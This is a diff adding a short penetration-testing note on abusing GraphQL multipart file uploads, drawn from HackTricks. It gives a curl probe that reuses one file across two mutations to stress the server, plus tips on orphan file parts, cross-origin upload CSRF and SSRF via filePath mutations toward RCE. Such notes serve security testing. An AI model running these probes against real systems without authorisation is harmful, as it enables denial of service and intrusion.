@@ -1,0 +1,11 @@
+# GraphQL Upload-scalar (multipart) abuse. Source: HackTricks. Route file content to ../../vulnerabilities/file_upload/.
+
+## Variable-reuse probe (same file referenced in two args -> double read / memory pressure)
+curl -X POST https://target/graphql \
+  -F 'operations={"query":"mutation($f: Upload!){a:uploadAvatar(file:$f){id} b:uploadAvatar(file:$f){id}}","variables":{"f":null}}' \
+  -F 'map={"0":["variables.f"]}' \
+  -F '0=@/tmp/poc.bin'
+
+## Also try: malformed `map` with an EXTRA unreferenced file part (orphan) -> watch resp time / tmp growth / proxy errors.
+## multipart/form-data is a "simple request" -> cross-origin upload CSRF without preflight even if the app is "JSON only".
+## createMediaItem-style mutations taking a filePath/URL -> test SSRF (WPGraphQL CVE-2023-23684 -> RCE).
